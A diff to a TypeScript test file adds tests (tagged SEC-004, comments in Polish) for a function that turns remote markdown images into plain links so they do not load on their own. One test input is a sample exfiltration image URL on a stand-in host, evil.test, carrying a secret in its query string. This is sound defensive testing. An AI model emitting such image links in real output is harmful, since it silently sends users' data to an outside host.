@@ -1,5 +1,5 @@
 import { escapeHtml } from '@/utils/html';
-import { escapeRawHtmlTags } from '@/utils/markdownHtml';
+import { escapeRawHtmlTags, linkRemoteImages } from '@/utils/markdownHtml';
 
 describe('markdownHtml', () => {
   describe('escapeRawHtmlTags', () => {
@@ -291,6 +291,27 @@ describe('markdownHtml', () => {
         '&lt;!-- closed --&gt;',
         '    <html-following-code>',
       ].join('\n'));
+    });
+  });
+
+  describe('linkRemoteImages (SEC-004)', () => {
+    it('zdalny obraz staje sie linkiem — nic nie laduje sie samo', () => {
+      expect(linkRemoteImages('x ![wykres](https://evil.test/p.png?d=sekret) y'))
+        .toBe('x [🖼 wykres](https://evil.test/p.png?d=sekret) y');
+      expect(linkRemoteImages('![](http://a.test/i.gif "tytul")'))
+        .toBe('[🖼](http://a.test/i.gif "tytul")');
+    });
+
+    it('lokalne obrazy, kod i zwykle linki zostaja', () => {
+      const md = [
+        '![lokalny](assets/a.png)',
+        '[link](https://a.test)',
+        '`![w kodzie](https://a.test/x.png)`',
+        '```',
+        '![w bloku](https://a.test/x.png)',
+        '```',
+      ].join('\n');
+      expect(linkRemoteImages(md)).toBe(md);
     });
   });
 });
